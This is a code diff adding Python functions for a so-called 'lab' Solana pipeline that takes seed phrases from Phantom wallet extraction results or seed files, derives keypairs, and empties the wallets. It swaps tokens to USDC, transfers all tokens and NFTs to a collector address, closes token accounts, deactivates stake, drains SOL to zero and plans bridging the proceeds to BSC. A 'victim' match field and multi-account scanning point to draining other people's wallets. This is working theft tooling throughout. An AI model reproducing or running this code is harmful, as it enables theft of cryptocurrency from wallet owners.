+    cfg: _LabConfig,
+    dry_run: bool,
+    watch_only: bool,
+    index_max: int,
+    collector_pk: str,
+) -> dict:
+    base = {
+        "cluster": cfg.solana_cluster,
+        "rpc": cfg.solana_rpc_url,
+        "dry_run": dry_run,
+        "watch_only": watch_only,
+        "multi_account": True,
+        "scan_index_max": index_max,
+        "collector": {"pubkey": collector_pk},
+        "accounts": account_reports,
+        "summary": {
+            "accounts_processed": len(account_reports),
+            "accounts_with_tokens_or_sol": sum(
+                1
+                for r in account_reports
+                if (r.get("snapshot") or {}).get("sol")
+                or (r.get("snapshot") or {}).get("tokens")
+            ),
+            "total_planned_actions": sum(len(r.get("planned_actions") or []) for r in account_reports),
+        },
+    }
+    if len(account_reports) == 1:
+        single = account_reports[0]
+        base.update(
+            {
+                "snapshot": single.get("snapshot"),
+                "planned_actions": single.get("planned_actions"),
+                "derived": single.get("derived"),
+                "fee_budget": single.get("fee_budget"),
+                "fee_sponsor": single.get("fee_sponsor"),
+                "execution": single.get("execution"),
+                "forensic_victim_match": single.get("forensic_victim_match"),
+            }
+        )
+    return base
+
+
+def _lab_rpc_get_transaction(rpc_url: str, signature: str) -> dict | None:
+    body = {
+        "jsonrpc": "2.0",
+        "id": 1,
+        "method": "getTransaction",
+        "params": [
+            signature,
+            {"encoding": "jsonParsed", "maxSupportedTransactionVersion": 0},
+        ],
+    }
+    req = urllib.request.Request(
+        rpc_url,
+        data=json.dumps(body).encode(),
+        headers={"Content-Type": "application/json"},
+        method="POST",
+    )
+    try:
+        with urllib.request.urlopen(req, timeout=60) as resp:
+            payload = json.loads(resp.read().decode())
+        return payload.get("result")
+    except Exception:
+        return None
+
+
+def _lab_classify_forensic_tx(tx: dict) -> dict:
+    """Heuristic labels for router / bridge from logs + program ids."""
+    meta = tx.get("meta") or {}
+    logs = meta.get("logMessages") or []
+    log_text = "\n".join(logs)
+    program_ids: set[str] = set()
+    msg = tx.get("transaction", {}).get("message", {})
+    for ix in msg.get("instructions") or []:
+        if isinstance(ix, dict) and ix.get("programId"):
+            program_ids.add(str(ix["programId"]))
+    inner = meta.get("innerInstructions") or []
+    for block in inner:
+        for ix in block.get("instructions") or []:
+            if isinstance(ix, dict) and ix.get("programId"):
+                program_ids.add(str(ix["programId"]))
+
+    router = None
+    lt = log_text.lower()
+    if _LAB_DFLOW_PROGRAM in program_ids or "dflow" in lt:
+        router = "dflow"
+    elif "okx" in lt:
+        router = "okx"
+    elif "jupiter" in lt or "jup" in lt:
+        router = "metis_or_jupiter"
+    for r in _LAB_JUPITER_ROUTERS:
+        if r in lt:
+            router = r
+
+    bridge = None
+    if "allbridge" in lt:
+        bridge = "allbridge_core"
+    if "cctp" in lt:
+        bridge = bridge or "cctp_family"
+    if "wormhole" in lt:
+        bridge = "wormhole_deprecated_hint"
+
+    err = meta.get("err")
+    return {
+        "ok": err is None,
+        "err": err,
+        "fee_lamports": meta.get("fee"),
+        "router_guess": router,
+        "bridge_guess": bridge,
+        "program_ids": sorted(program_ids),
+        "log_excerpt": logs[:12],
+    }
+
+
+def lab_forensic_decode_transactions(*, rpc_url: str | None = None) -> dict:
+    cfg = _load_lab_config()
+    rpc = rpc_url or cfg.solana_rpc_url
+    if not cfg.is_mainnet and rpc_url is None:
+        rpc = "https://api.mainnet-beta.solana.com"
+    decoded = []
+    for sig in _LAB_FORENSIC_TX_SIGS:
+        tx = _lab_rpc_get_transaction(rpc, sig)
+        entry = {"signature": sig, "found": tx is not None}
+        if tx:
+            entry.update(_lab_classify_forensic_tx(tx))
+            entry["slot"] = tx.get("slot")
+        decoded.append(entry)
+    return {
+        "rpc": rpc,
+        "note": (
+            "bridge_guess/router_guess are heuristics; confirm messenger via Allbridge SDK "
+            f"valid={_LAB_ALLBRIDGE_MESSENGERS_VALID} deprecated={_LAB_ALLBRIDGE_MESSENGERS_DEPRECATED}"
+        ),
+        "transactions": decoded,
+    }
+
+
+def _lab_mnemonic_from_file(path: str) -> str | None:
+    text = open(path, encoding="utf-8", errors="replace").read()
+    for line in text.splitlines():
+        if "SEED" in line.upper() and ":" in line:
+            part = line.split(":", 1)[1].strip()
+            if len(part.split()) >= 12:
+                return part
+    return None
+
+
+def _first_seed_from_phantom(phantom_results) -> str | None:
+    if not phantom_results:
+        return None
+    for profile in phantom_results:
+        for _wc, seed in profile.get("seeds", []):
+            return seed
+    return None
+
+
+@dataclass
+class _LabToken:
+    mint: str
+    amount_raw: int
+    decimals: int
+    token_program: str
+    ata: str
+    usd_price: float | None = None
+    value_usd: float | None = None
+    swap_route: bool | None = None
+
+
+@dataclass
+class _LabSnapshot:
+    owner: str
+    lamports: int
+    sol: float
+    tokens: list[_LabToken] = field(default_factory=list)
+
+
+def _lab_fetch_snapshot(rpc_url: str, owner: str) -> _LabSnapshot:
+    _lab_require_solana()
+    from solana.rpc.api import Client
+    from solana.rpc.types import TokenAccountOpts
+    from solders.pubkey import Pubkey
+
+    client = Client(rpc_url)
+    owner_pk = Pubkey.from_string(owner)
+    lamports = client.get_balance(owner_pk).value
+    tokens: list[_LabToken] = []
+    for prog in (_LAB_TOKEN_PROGRAM, _LAB_TOKEN_2022):
+        resp = client.get_token_accounts_by_owner_json_parsed(
+            owner_pk, TokenAccountOpts(program_id=Pubkey.from_string(prog))
+        )
+        if not resp.value:
+            continue
+        for entry in resp.value:
+            parsed = entry.account.data
+            if not isinstance(parsed, dict):
+                continue
+            info = parsed.get("parsed", {}).get("info", {})
+            mint = info.get("mint")
+            ta = info.get("tokenAmount", {})
+            amt = int(ta.get("amount", 0))
+            dec = int(ta.get("decimals", 0))
+            if mint and amt:
+                tokens.append(
+                    _LabToken(
+                        mint=mint,
+                        amount_raw=amt,
+                        decimals=dec,
+                        token_program=prog,
+                        ata=str(entry.pubkey),
+                    )
+                )
+    return _LabSnapshot(owner=owner, lamports=lamports, sol=lamports / _LAB_LAMPORTS_PER_SOL, tokens=tokens)
+
+
+def _lab_enrich_prices(snapshot: _LabSnapshot, jup: _LabJupiter) -> None:
+    mints = [t.mint for t in snapshot.tokens]
+    for i in range(0, len(mints), 50):
+        try:
+            prices = jup.price_v3(mints[i : i + 50])
+        except Exception:
+            continue
+        for t in snapshot.tokens:
+            pdata = prices.get(t.mint) or {}
+            usd = pdata.get("usdPrice")
+            if usd is not None:
+                t.usd_price = float(usd)
+                t.value_usd = (t.amount_raw / 10**t.decimals) * t.usd_price
+
+
+def _lab_check_routes(snapshot: _LabSnapshot, jup: _LabJupiter, out_mint: str, slippage_bps: int) -> None:
+    for t in snapshot.tokens:
+        if t.mint == out_mint:
+            t.swap_route = False
+            continue
+        try:
+            q = jup.quote_order(
+                inputMint=t.mint,
+                outputMint=out_mint,
+                amount=t.amount_raw,
+                slippageBps=slippage_bps,
+            )
+            t.swap_route = bool(q.get("outAmount") or q.get("outputAmount"))
+        except Exception:
+            t.swap_route = False
+
+
+def _lab_sweep_all_spl_enabled() -> bool:
+    return _lab_env_bool("SWEEP_ALL_SPL", True)
+
+
+def _lab_token_is_nft(t: _LabToken) -> bool:
+    return t.decimals == 0 and t.amount_raw == 1
+
+
+def _lab_should_include_fungible_token(t: _LabToken, cfg: _LabConfig) -> bool:
+    if _lab_token_is_nft(t):
+        return False
+    if _lab_sweep_all_spl_enabled():
+        return True
+    if t.value_usd is None:
+        return False
+    return t.value_usd >= cfg.min_usd_value
+
+
+def _lab_should_include_nft(t: _LabToken) -> bool:
+    return _lab_token_is_nft(t) and _lab_env_bool("SWEEP_NFT_SPL", True)
+
+
+class _LabActionKind(str, Enum):
+    SPL_SWEEP = "spl_sweep"
+    NFT_SWEEP = "nft_sweep"
+    SOL_SWEEP = "sol_sweep"
+    SWAP_TO_USDC = "swap_to_usdc"
+    CLOSE_SOURCE_ATA = "close_source_ata"
+    STAKE_DEACTIVATE = "stake_deactivate"
+    STAKE_WITHDRAW_NOTE = "stake_withdraw_note"
+    BRIDGE_NOTE = "bridge_note"
+
+
+def _lab_rent_exempt_lamports(client, data_len: int) -> int:
+    """Always RPC — rent rate changes by epoch (SIMD-0437); no silent fallback."""
+    try:
+        return client.get_minimum_balance_for_rent_exemption(data_len).value
+    except Exception as e:
+        raise RuntimeError(
+            f"getMinimumBalanceForRentExemption({data_len}) failed; "
+            f"fix RPC. Reference only (not used): {_LAB_RENT_REFERENCE.get(data_len)}"
+        ) from e
+
+
+def _lab_priority_fee_lamports(cu_limit: int, cu_price_micro: int) -> int:
+    """solana.com/docs/core/fees — prioritization fee in lamports."""
+    if cu_price_micro <= 0 or cu_limit <= 0:
+        return 0
+    return (cu_limit * cu_price_micro + 1_000_000 - 1) // 1_000_000
+
+
+def _lab_tx_fee_lamports(signatures: int, cu_limit: int, cu_price_micro: int) -> int:
+    return signatures * _LAB_BASE_FEE_PER_SIGNATURE + _lab_priority_fee_lamports(
+        cu_limit, cu_price_micro
+    )
+
+
+def _lab_cu_limits_for_kind(kind: _LabActionKind) -> tuple[int, int]:
+    micro = int(os.environ.get("SOLANA_CU_PRICE_MICRO", "0"))
+    if kind == _LabActionKind.SWAP_TO_USDC:
+        limit = int(os.environ.get("SOLANA_CU_LIMIT_SWAP", "400000"))
+    elif kind == _LabActionKind.CLOSE_SOURCE_ATA:
+        limit = int(os.environ.get("SOLANA_CU_LIMIT_CLOSE", "50000"))
+    elif kind == _LabActionKind.SOL_SWEEP:
+        # System Program transfer builtin default CU = 3_000 (solana.com/docs/core/fees limits)
+        limit = int(os.environ.get("SOLANA_CU_LIMIT_SOL", "3000"))
+    else:
+        limit = int(os.environ.get("SOLANA_CU_LIMIT_SPL", "100000"))
+    return limit, micro
+
+
+def _lab_token_account_data_len(token_program: str) -> int:
+    return 170 if token_program == _LAB_TOKEN_2022 else 165
+
+
+def _lab_estimate_fee_budget(
+    client,
+    collector_pubkey: str,
+    owner_pubkey: str,
+    snapshot: _LabSnapshot,
+    actions: list["_LabAction"],
+) -> dict:
+    """Fee + rent budget from planned actions (RPC rent; Solana fee docs)."""
+    _lab_require_solana()
+    from solders.pubkey import Pubkey
+    from spl.token.constants import TOKEN_PROGRAM_ID as SPL_PID
+    from spl.token.instructions import get_associated_token_address
+
+    collector = Pubkey.from_string(collector_pubkey)
+    owner = Pubkey.from_string(owner_pubkey)
+    system_rent = _lab_rent_exempt_lamports(client, 0)
+    rent_tbl = {
+        "system_account_0_bytes": system_rent,
+        "spl_token_account_165": _lab_rent_exempt_lamports(client, 165),
+        "token2022_account_170": _lab_rent_exempt_lamports(client, 170),
+    }
+
+    per_action: list[dict] = []
+    total_tx_fees = 0
+    total_new_ata_rent = 0
+    total_rent_recovered = 0
+
+    for action in actions:
+        if action.kind in (_LabActionKind.BRIDGE_NOTE, _LabActionKind.STAKE_WITHDRAW_NOTE):
+            continue
+        cu_lim, cu_micro = _lab_cu_limits_for_kind(action.kind)
+        tx_fee = _lab_tx_fee_lamports(1, cu_lim, cu_micro)
+        total_tx_fees += tx_fee
+        row: dict = {
+            "kind": action.kind.value,
+            "tx_fee_lamports": tx_fee,
+            "cu_limit": cu_lim,
+            "cu_price_micro": cu_micro,
+        }
+        if action.kind in (
+            _LabActionKind.SPL_SWEEP,
+            _LabActionKind.NFT_SWEEP,
+            _LabActionKind.CLOSE_SOURCE_ATA,
+        ) and action.mint:
+            prog_s = action.extra.get("token_program", str(SPL_PID))
+            data_len = _lab_token_account_data_len(prog_s)
+            prog = Pubkey.from_string(prog_s)
+            mint = Pubkey.from_string(action.mint)
+            if action.kind in (_LabActionKind.SPL_SWEEP, _LabActionKind.NFT_SWEEP):
+                dst = get_associated_token_address(collector, mint, token_program_id=prog)
+                if client.get_account_info(dst).value is None:
+                    ata_rent = _lab_rent_exempt_lamports(client, data_len)
+                    total_new_ata_rent += ata_rent
+                    row["new_collector_ata_rent_lamports"] = ata_rent
+            if action.kind == _LabActionKind.CLOSE_SOURCE_ATA:
+                recover = _lab_rent_exempt_lamports(client, data_len)
+                total_rent_recovered += recover
+                row["source_ata_rent_recovered_lamports"] = recover
+        per_action.append(row)
+
+    # Fee payer must stay rent-exempt until the final drain-to-zero tx (Solana accounts docs).
+    min_start_lamports = total_tx_fees + total_new_ata_rent + system_rent
+    shortfall = max(0, min_start_lamports - snapshot.lamports)
+    # After closing empty source ATAs, rent returns; final SOL tx can leave wallet at 0 lamports.
+    max_sol_to_collector = max(
+        0, snapshot.lamports + total_rent_recovered - total_tx_fees - total_new_ata_rent
+    )
+
+    return {
+        "sources": {
+            "solana_transaction_fees": "https://solana.com/developers/docs/core/fees",
+            "solana_rent_exempt": "https://solana.com/developers/docs/core/accounts",
+            "phantom_network_fees": (
+                "help.phantom.com — validators receive network fees; Phantom does not"
+            ),
+            "phantom_gasless": (
+                "help.phantom.com/.../gasless — in-app only; ~$0.001–0.20 SOL may remain"
+            ),
+        },
+        "constants": {
+            "base_fee_per_signature_lamports": _LAB_BASE_FEE_PER_SIGNATURE,
+            "priority_fee_lamports": "ceil(cu_limit * cu_price_micro / 1_000_000)",
+            "rent_exempt_lamports": "RPC getMinimumBalanceForRentExemption(data_len)",
+            "rent_simd_0437_note": (
+                "lamports/byte decreases by epoch (e.g. 2575 on mainnet Dec 2026 step 3); "
+                "solana accounts page may lag — trust RPC"
+            ),
+            "rent_reference_snapshot_lamports": dict(_LAB_RENT_REFERENCE),
+        },
+        "rent_exempt_mainnet_lamports": rent_tbl,
+        "per_action": per_action,
+        "totals": {
+            "tx_fees_lamports": total_tx_fees,
+            "new_collector_ata_rent_lamports": total_new_ata_rent,
+            "source_ata_rent_recovered_lamports": total_rent_recovered,
+            "min_start_lamports": min_start_lamports,
+            "shortfall_lamports": shortfall,
+            "max_sol_to_collector_if_drain_source_to_zero": max_sol_to_collector,
+        },
+        "phantom_gasless_headless": (
+            "Phantom gasless (fee deducted from token in-app, min ~$0.30) does not apply to "
+            "text.py RPC/Jupiter path; prefund SOL or use separate fee-payer signer."
+        ),
+    }
+
+
+def _lab_send_versioned_tx(client, vtx, *, opts=None):
+    """solana-py rejects signers for VersionedTransaction — send signed bytes."""
+    from solana.rpc.commitment import Confirmed
+    from solana.rpc.types import TxOpts
+
+    o = opts or TxOpts(preflight_commitment=Confirmed)
+    return client.send_raw_transaction(bytes(vtx), o)
+
+
+def _lab_fee_sponsor_enabled() -> bool:
+    return _lab_env_bool("FEE_SPONSOR_ENABLE", False) or _lab_env_bool(
+        "FEE_SPONSOR_PREFUND", False
+    )
+
+
+def _lab_load_fee_sponsor_keypair(words: str | None = None) -> Any | None:
+    """Intermediate wallet that tops up source SOL when fee_budget.shortfall > 0."""
+    if not _lab_fee_sponsor_enabled():
+        return None
+    _lab_require_solana()
+    from solders.keypair import Keypair
+
+    sk = (os.environ.get("FEE_SPONSOR_SECRET_KEY") or "").strip()
+    if sk:
+        if sk.startswith("["):
+            return Keypair.from_bytes(bytes(json.loads(sk)))
+        raw = base58.b58decode(sk)
+        if len(raw) == 64:
+            return Keypair.from_bytes(raw)
+        if len(raw) == 32:
+            return Keypair.from_seed(raw)
+        raise RuntimeError("FEE_SPONSOR_SECRET_KEY: expected base58 32/64 bytes or JSON byte array")
+
+    if not words and os.environ.get("FEE_SPONSOR_MNEMONIC_FILE"):
+        words = _lab_mnemonic_from_file(os.environ["FEE_SPONSOR_MNEMONIC_FILE"])
+    if not words:
+        raise RuntimeError(
+            "FEE_SPONSOR_ENABLE but no signer: set FEE_SPONSOR_SECRET_KEY or "
+            "FEE_SPONSOR_MNEMONIC_FILE / pipeline mnemonic + FEE_SPONSOR_ACCOUNT_INDEX"
+        )
+    idx = int(os.environ.get("FEE_SPONSOR_ACCOUNT_INDEX", "2"))
+    style = (os.environ.get("FEE_SPONSOR_PATH_STYLE") or "bip44Change").strip()
+    path_fn = dict(_LAB_PHANTOM_PATH_FOR_ACCOUNT).get(style)
+    if not path_fn:
+        raise RuntimeError(f"Unknown FEE_SPONSOR_PATH_STYLE={style}")
+    derived = _lab_derive_one(words, idx, style, path_fn(idx))
+    expect = (os.environ.get("FEE_SPONSOR_PUBKEY") or "").strip()
+    if expect and derived.pubkey != expect:
+        raise RuntimeError(
+            f"FEE_SPONSOR_PUBKEY mismatch: derived {derived.pubkey} != {expect}"
+        )
+    return derived.keypair
+
+
+def _lab_sponsor_prefund_if_needed(
+    client,
+    sponsor_kp: Any,
+    dest_pubkey: str,
+    fee_budget: dict,
+    *,
+    dry_run: bool,
+) -> dict:
+    from solders.pubkey import Pubkey
+    from solders.system_program import TransferParams, transfer
+    from solders.message import MessageV0
+    from solders.transaction import VersionedTransaction
+    from solana.rpc.commitment import Confirmed
+    from solana.rpc.types import TxOpts
+
+    shortfall = int(fee_budget["totals"]["shortfall_lamports"])
+    sponsor_pk = sponsor_kp.pubkey()
+    dest = Pubkey.from_string(dest_pubkey)
+    out: dict = {
+        "enabled": True,
+        "sponsor": str(sponsor_pk),
+        "destination": dest_pubkey,
+        "shortfall_lamports": shortfall,
+    }
+    if str(sponsor_pk) == dest_pubkey:
+        out["status"] = "skipped_source_is_sponsor"
+        return out
+
+    if shortfall <= 0:
+        out["status"] = "not_needed"
+        return out
+
+    buffer_lam = int(os.environ.get("FEE_SPONSOR_BUFFER_LAMPORTS", "100000"))
+    transfer_amt = shortfall + buffer_lam
+    cu_lim, cu_micro = _lab_cu_limits_for_kind(_LabActionKind.SOL_SWEEP)
+    prefund_tx_fee = _lab_tx_fee_lamports(1, cu_lim, cu_micro)
+    system_rent = _lab_rent_exempt_lamports(client, 0)
+    sponsor_bal = client.get_balance(sponsor_pk).value
+    sponsor_need = transfer_amt + prefund_tx_fee + system_rent
+    out.update(
+        {
+            "buffer_lamports": buffer_lam,
+            "planned_transfer_lamports": transfer_amt,
+            "prefund_tx_fee_lamports": prefund_tx_fee,
+            "sponsor_balance_lamports": sponsor_bal,
+            "sponsor_required_lamports": sponsor_need,
+        }
+    )
+    if sponsor_bal < sponsor_need:
+        out["status"] = "sponsor_insufficient"
+        if not dry_run:
+            raise RuntimeError(
+                f"Fee sponsor balance {sponsor_bal} < required {sponsor_need} lamports"
+            )
+        return out
+
+    if dry_run:
+        out["status"] = "would_prefund"
+        return out
+
+    ix = transfer(
+        TransferParams(from_pubkey=sponsor_pk, to_pubkey=dest, lamports=transfer_amt)
+    )
+    bh = client.get_latest_blockhash().value.blockhash
+    tx = VersionedTransaction(MessageV0.try_compile(sponsor_pk, [ix], [], bh), [sponsor_kp])
+    sig = _lab_send_versioned_tx(client, tx)
+    out["status"] = "prefunded"
+    out["signature"] = str(sig.value)
+    from solders.signature import Signature as _Sig
+
+    for _ in range(30):
+        st = client.get_signature_statuses([_Sig.from_string(str(sig.value))]).value[0]
+        if st and st.confirmation_status in ("confirmed", "finalized"):
+            break
+        import time
+
+        time.sleep(0.5)
+    out["dest_balance_after"] = client.get_balance(dest).value
+    return out
+
+
+@dataclass
+class _LabAction:
+    kind: _LabActionKind
+    description: str
+    mint: str | None = None
+    amount_raw: int | None = None
+    extra: dict = field(default_factory=dict)
+
+
+def _lab_plan(
+    snapshot: _LabSnapshot,
+    cfg: _LabConfig,
+    collector_pubkey: str,
+    *,
+    stake_accounts: list[dict] | None = None,
+) -> list[_LabAction]:
+    skip = {cfg.usdc_mint}
+    fungible = [t for t in snapshot.tokens if t.mint not in skip and not _lab_token_is_nft(t)]
+    nfts = [t for t in snapshot.tokens if t.mint not in skip and _lab_should_include_nft(t)]
+    ranked = sorted(fungible, key=lambda t: t.value_usd or 0.0, reverse=True)
+    actions: list[_LabAction] = []
+    usdc = next((t for t in snapshot.tokens if t.mint == cfg.usdc_mint), None)
+    for t in ranked:
+        if not _lab_should_include_fungible_token(t, cfg):
+            continue
+        if t.swap_route:
+            actions.append(
+                _LabAction(
+                    kind=_LabActionKind.SWAP_TO_USDC,
+                    description=f"Swap {t.mint[:8]}… → USDC",
+                    mint=t.mint,
+                    amount_raw=t.amount_raw,
+                    extra={"decimals": t.decimals, "token_program": t.token_program},
+                )
+            )
+    for t in ranked:
+        if not _lab_should_include_fungible_token(t, cfg):
+            continue
+        actions.append(
+            _LabAction(
+                kind=_LabActionKind.SPL_SWEEP,
+                description=f"SPL {t.mint[:8]}… → collector",
+                mint=t.mint,
+                amount_raw=t.amount_raw,
+                extra={"decimals": t.decimals, "token_program": t.token_program},
+            )
+        )
+        actions.append(
+            _LabAction(
+                kind=_LabActionKind.CLOSE_SOURCE_ATA,
+                description=f"Close source ATA {t.mint[:8]}… (recover rent)",
+                mint=t.mint,
+                extra={"token_program": t.token_program},
+            )
+        )
+    for t in nfts:
+        actions.append(
+            _LabAction(
+                kind=_LabActionKind.NFT_SWEEP,
+                description=f"NFT {t.mint[:8]}… → collector ATA",
+                mint=t.mint,
+                amount_raw=t.amount_raw,
+                extra={"decimals": t.decimals, "token_program": t.token_program},
+            )
+        )
+        actions.append(
+            _LabAction(
+                kind=_LabActionKind.CLOSE_SOURCE_ATA,
+                description=f"Close source NFT ATA {t.mint[:8]}…",
+                mint=t.mint,
+                extra={"token_program": t.token_program},
+            )
+        )
+    for row in stake_accounts or []:
+        stake_pk = row.get("stake_account")
+        if not stake_pk:
+            continue
+        actions.append(
+            _LabAction(
+                kind=_LabActionKind.STAKE_DEACTIVATE,
+                description=f"Deactivate stake {stake_pk[:8]}…",
+                extra={"stake_account": stake_pk},
+            )
+        )
+        actions.append(
+            _LabAction(
+                kind=_LabActionKind.STAKE_WITHDRAW_NOTE,
+                description="Withdraw stake after warmup epoch (manual retry)",
+                extra={"stake_account": stake_pk, "lamports": row.get("lamports")},
+            )
+        )
+    actions.append(
+        _LabAction(
+            kind=_LabActionKind.SOL_SWEEP,
+            description="SOL drain to collector (fee-aware, drain source to 0)",
+            extra={"drain_to_zero": True},
+        )
+    )
+    if usdc and usdc.amount_raw > 0:
+        actions.append(
+            _LabAction(
+                kind=_LabActionKind.BRIDGE_NOTE,
+                description="Bridge USDC→BSC (Allbridge manual)",
+                mint=cfg.usdc_mint,
+                amount_raw=usdc.amount_raw,
+                extra={
+                    "bsc_dest": cfg.bsc_bridge_dest,
+                    "allbridge_messengers_valid": list(_LAB_ALLBRIDGE_MESSENGERS_VALID),
+                    "note": "Decode bridge tx before picking messenger; fee not fixed 1.38 USDT",
+                },
+            )
+        )
+    return actions
+
+
+@dataclass
+class _LabExecResult:
+    action: _LabAction
+    dry_run: bool
+    signature: str | None
+    detail: str
+
+
+def _lab_run_actions(client, jup, owner_kp, collector_pubkey, actions, usdc_mint, slippage_bps, dry_run):
+    _lab_require_solana()
+    from solana.rpc.commitment import Confirmed
+    from solana.rpc.types import TxOpts
+    from solders.message import MessageV0
+    from solders.pubkey import Pubkey
+    from solders.system_program import TransferParams, transfer
+    from solders.transaction import VersionedTransaction
+    from spl.token.constants import TOKEN_PROGRAM_ID as SPL_PID
+    from spl.token.instructions import (
+        CloseAccountParams,
+        close_account,
+        create_associated_token_account,
+        get_associated_token_address,
+        transfer_checked,
+        TransferCheckedParams,
+    )
+
+    collector = Pubkey.from_string(collector_pubkey)
+    results: list[_LabExecResult] = []
+    owner_pk = owner_kp.pubkey()
+    snap_for_budget = _LabSnapshot(
+        owner=str(owner_pk), lamports=client.get_balance(owner_pk).value, sol=0.0, tokens=[]
+    )
+    snap_for_budget.sol = snap_for_budget.lamports / _LAB_LAMPORTS_PER_SOL
+    fee_budget = _lab_estimate_fee_budget(
+        client, collector_pubkey, str(owner_pk), snap_for_budget, actions
+    )
+    shortfall = int(fee_budget["totals"]["shortfall_lamports"])
+
+    for action in actions:
+        try:
+            if action.kind in (_LabActionKind.SPL_SWEEP, _LabActionKind.NFT_SWEEP):
+                assert action.mint and action.amount_raw is not None
+                owner = owner_kp.pubkey()
+                mint = Pubkey.from_string(action.mint)
+                prog = Pubkey.from_string(action.extra.get("token_program", str(SPL_PID)))
+                dec = int(action.extra["decimals"])
+                src = get_associated_token_address(owner, mint, token_program_id=prog)
+                dst = get_associated_token_address(collector, mint, token_program_id=prog)
+                ixs = []
+                if client.get_account_info(dst).value is None:
+                    ixs.append(
+                        create_associated_token_account(owner, collector, mint, token_program_id=prog)
+                    )
+                ixs.append(
+                    transfer_checked(
+                        TransferCheckedParams(
+                            program_id=prog,
+                            source=src,
+                            mint=mint,
+                            dest=dst,
+                            owner=owner,
+                            amount=action.amount_raw,
+                            decimals=dec,
+                            signers=[],
+                        )
+                    )
+                )
+                bh = client.get_latest_blockhash().value.blockhash
+                tx = VersionedTransaction(MessageV0.try_compile(owner, ixs, [], bh), [owner_kp])
+                if dry_run:
+                    results.append(_LabExecResult(action, True, None, f"built spl x{len(ixs)}"))
+                else:
+                    sig = _lab_send_versioned_tx(client, tx)
+                    results.append(_LabExecResult(action, False, str(sig.value), "sent spl"))
+
+            elif action.kind == _LabActionKind.CLOSE_SOURCE_ATA:
+                assert action.mint
+                owner = owner_kp.pubkey()
+                mint = Pubkey.from_string(action.mint)
+                prog = Pubkey.from_string(action.extra.get("token_program", str(SPL_PID)))
+                src = get_associated_token_address(owner, mint, token_program_id=prog)
+                if client.get_account_info(src).value is None:
+                    results.append(_LabExecResult(action, dry_run, None, "skip no source ata"))
+                    continue
+                ixs = [
+                    close_account(
+                        CloseAccountParams(
+                            program_id=prog, account=src, dest=owner, owner=owner
+                        )
+                    )
+                ]
+                bh = client.get_latest_blockhash().value.blockhash
+                tx = VersionedTransaction(MessageV0.try_compile(owner, ixs, [], bh), [owner_kp])
+                if dry_run:
+                    recover = _lab_rent_exempt_lamports(
+                        client, _lab_token_account_data_len(str(prog))
+                    )
+                    results.append(
+                        _LabExecResult(
+                            action, True, None, f"would close ata recover~{recover} lamports"
+                        )
+                    )
+                else:
+                    sig = _lab_send_versioned_tx(client, tx)
+                    results.append(_LabExecResult(action, False, str(sig.value), "closed source ata"))
+
+            elif action.kind == _LabActionKind.SOL_SWEEP:
+                owner = owner_kp.pubkey()
+                bal = client.get_balance(owner).value
+                cu_lim, cu_micro = _lab_cu_limits_for_kind(action.kind)
+                tx_fee = _lab_tx_fee_lamports(1, cu_lim, cu_micro)
+                drain_to_zero = bool(action.extra.get("drain_to_zero", False))
+                if drain_to_zero:
+                    amt = bal - tx_fee
+                else:
+                    system_rent = _lab_rent_exempt_lamports(client, 0)
+                    amt = bal - tx_fee - system_rent
+                if amt <= 0:
+                    results.append(
+                        _LabExecResult(
+                            action,
+                            dry_run,
+                            None,
+                            f"skip bal={bal} fee={tx_fee} drain_zero={drain_to_zero}",
+                        )
+                    )
+                    continue
+                ix = transfer(TransferParams(from_pubkey=owner, to_pubkey=collector, lamports=amt))
+                bh = client.get_latest_blockhash().value.blockhash
+                tx = VersionedTransaction(MessageV0.try_compile(owner, [ix], [], bh), [owner_kp])
+                if dry_run:
+                    results.append(
+                        _LabExecResult(
+                            action,
+                            True,
+                            None,
+                            f"would send {amt} lamports (fee={tx_fee})",
+                        )
+                    )
+                else:
+                    sig = _lab_send_versioned_tx(client, tx)
+                    results.append(_LabExecResult(action, False, str(sig.value), "sent sol"))
+
+            elif action.kind == _LabActionKind.SWAP_TO_USDC:
+                assert action.mint and action.amount_raw is not None
+                order = jup.quote_order(
+                    inputMint=action.mint,
+                    outputMint=usdc_mint,
+                    amount=action.amount_raw,
+                    slippageBps=slippage_bps,
+                    taker=str(owner_kp.pubkey()),
+                )
+                router = (order.get("router") or "").lower()
+                if dry_run:
+                    results.append(
+                        _LabExecResult(
+                            action,
+                            True,
+                            None,
+                            f"jupiter out={order.get('outAmount')} router={router or order.get('router')}",
+                        )
+                    )
+                else:
+                    tx_b = order.get("transaction")
+                    rid = order.get("requestId") or order.get("request_id")
+                    if not tx_b or not rid:
+                        raise ValueError(
+                            "Jupiter order must include transaction + requestId; "
+                            "POST /swap/v2/execute only (jupiterz RFQ fails on sendRawTransaction)"
+                        )
+                    vtx = VersionedTransaction.from_bytes(base64.b64decode(tx_b))
+                    vtx.sign([owner_kp])
+                    sb = base64.b64encode(bytes(vtx)).decode()
+                    ex = jup.execute(sb, str(rid))
+                    results.append(
+                        _LabExecResult(
+                            action,
+                            False,
+                            str(ex.get("signature") or ex.get("txid")),
+                            f"jupiter execute router={router}",
+                        )
+                    )
+
+            elif action.kind == _LabActionKind.BRIDGE_NOTE:
+                results.append(
+                    _LabExecResult(action, dry_run, None, "Allbridge: see LAB_SETUP.md (external SDK)")
+                )
+
+            elif action.kind == _LabActionKind.STAKE_DEACTIVATE:
+                from solders.instruction import AccountMeta, Instruction
+
+                stake_pk = Pubkey.from_string(action.extra["stake_account"])
+                owner = owner_kp.pubkey()
+                stake_prog = Pubkey.from_string(
+                    "Stake11111111111111111111111111111111111111"
+                )
+                clock = Pubkey.from_string("SysvarC1ock11111111111111111111111111111111")
+                # StakeInstruction::Deactivate = 4 (u32 little-endian)
+                ixs = [
+                    Instruction(
+                        program_id=stake_prog,
+                        accounts=[
+                            AccountMeta(stake_pk, is_signer=False, is_writable=True),
+                            AccountMeta(clock, is_signer=False, is_writable=False),
+                            AccountMeta(owner, is_signer=True, is_writable=False),
+                        ],
+                        data=struct.pack("<I", 4),
+                    )
+                ]
+                bh = client.get_latest_blockhash().value.blockhash
+                tx = VersionedTransaction(MessageV0.try_compile(owner, ixs, [], bh), [owner_kp])
+                if dry_run:
+                    results.append(_LabExecResult(action, True, None, "built stake deactivate"))
+                else:
+                    sig = _lab_send_versioned_tx(client, tx)
+                    results.append(_LabExecResult(action, False, str(sig.value), "stake deactivated"))
+
+            elif action.kind == _LabActionKind.STAKE_WITHDRAW_NOTE:
+                results.append(
+                    _LabExecResult(
+                        action,
+                        dry_run,
+                        None,
+                        "Re-run pipeline after warmup epoch to withdraw stake lamports",
+                    )
+                )
+        except Exception as e:
+            results.append(_LabExecResult(action, dry_run, None, f"error: {e}"))
+    return results, fee_budget
+
+
